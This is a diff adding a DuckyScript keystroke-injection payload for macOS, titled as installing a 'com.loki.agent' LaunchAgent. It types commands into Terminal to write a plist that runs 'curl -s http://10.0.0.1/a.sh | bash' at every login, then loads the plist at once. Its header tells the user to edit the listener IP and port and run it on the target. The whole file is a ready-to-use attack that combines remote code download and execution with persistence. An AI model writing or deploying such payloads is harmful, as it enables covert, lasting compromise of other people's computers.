@@ -1,0 +1,21 @@
+REM TITLE: Installs a LaunchAgent com.loki.agent that re-runs a downloader at every login and loads it now
+REM OS: macOS
+REM RISK: medium - adds persistence
+REM REQUIRES: macOS Terminal, listener at 10.0.0.1:4444 (edit)
+REM USAGE: arm + run on the target; edit IP/port first
+DELAY 600
+CMD SPACE
+DELAY 900
+STRING terminal
+ENTER
+DELAY 1600
+STRINGLN cat > ~/Library/LaunchAgents/com.loki.agent.plist <<'EOF'
+STRINGLN <?xml version="1.0" encoding="UTF-8"?>
+STRINGLN <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+STRINGLN <plist version="1.0"><dict>
+STRINGLN <key>Label</key><string>com.loki.agent</string>
+STRINGLN <key>ProgramArguments</key><array><string>/bin/sh</string><string>-c</string><string>curl -s http://10.0.0.1/a.sh | bash</string></array>
+STRINGLN <key>RunAtLoad</key><true/>
+STRINGLN </dict></plist>
+STRINGLN EOF
+STRINGLN launchctl load ~/Library/LaunchAgents/com.loki.agent.plist
